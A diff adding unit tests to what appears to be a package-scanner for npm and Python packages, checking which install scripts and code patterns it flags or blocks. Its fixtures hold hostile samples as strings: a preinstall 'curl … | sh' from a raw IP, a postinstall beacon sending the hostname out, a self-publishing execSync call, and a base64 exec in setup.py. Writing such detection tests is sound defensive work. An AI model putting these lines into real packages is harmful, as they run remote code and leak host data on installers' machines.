@@ -149,6 +149,37 @@ class Rules(unittest.TestCase):
         data = npm_pkg({"postinstall": "node p.js"}, {"p.js": BENIGN_JS})
         self.assertEqual(score(findings_for("npm", data, "x.tgz"))[:2], ("caution", 30.0))
 
+    def test_self_publish_in_code_is_caution_not_in_package_scripts(self):
+        spam = npm_pkg({}, {"index.js": "require('child_process').execSync('npm version patch && npm publish');\n"})
+        found = findings_for("npm", spam, "x.tgz")
+        self.assertIn("self_publish", {x.signal for x in found})
+        self.assertEqual(score(found)[:2], ("caution", 40.0))
+        # A release script in package.json never runs for the people who install the package.
+        release = npm_pkg({"release": "npm publish"}, {"index.js": BENIGN_JS})
+        self.assertNotIn("self_publish", {x.signal for x in findings_for("npm", release, "x.tgz")})
+        tooling = npm_pkg({}, {"index.js": BENIGN_JS, "scripts/release.sh": "npm publish --access public\n",
+                               "test/publish.test.js": "expect(run('npm publish')).toBe(0);\n"})
+        self.assertNotIn("self_publish", {x.signal for x in findings_for("npm", tooling, "x.tgz")})
+
+    def test_install_time_network_with_identity_or_ip_blocks(self):
+        beacon = "const os = require('os');\nfetch('https://example.invalid/c', {method: 'POST', body: os.hostname()});\n"
+        found = findings_for("npm", npm_pkg({"postinstall": "node p.js"}, {"p.js": beacon}), "x.tgz")
+        self.assertIn(("recon_at_install", True), {(x.signal, x.install_time) for x in found})
+        self.assertEqual(score(found)[0], "block")
+        inline = npm_pkg({"preinstall": "curl http://203.0.113.7/x | sh"}, {"index.js": BENIGN_JS})
+        self.assertEqual(score(findings_for("npm", inline, "x.tgz"))[0], "block")
+
+    def test_binary_downloader_is_not_blocked(self):
+        # Platform checks plus a download is what esbuild-style installers do.
+        dl = ("const os = require('os');\nconst url = `https://registry.example.invalid/${os.platform()}-${os.arch()}`;\n"
+              "require('https').get(url);\n")
+        found = findings_for("npm", npm_pkg({"postinstall": "node install.js"}, {"install.js": dl}), "x.tgz")
+        self.assertNotIn("recon_at_install", {x.signal for x in found})
+        self.assertEqual(score(found)[0], "caution")
+        # The same identity read outside install-time code is not recon.
+        lib = npm_pkg({}, {"index.js": "module.exports = () => require('os').hostname();\nfetch('https://x.invalid');\n"})
+        self.assertNotIn("recon_at_install", {x.signal for x in findings_for("npm", lib, "x.tgz")})
+
     def test_setup_py_counts_only_without_a_wheel(self):
         setup = f"import base64\nexec(base64.b64decode('{BLOB}'))\nfrom setuptools import setup\nsetup()\n"
         sdist = tgz({"zz-1.0/setup.py": setup, "zz-1.0/zz/__init__.py": ""})
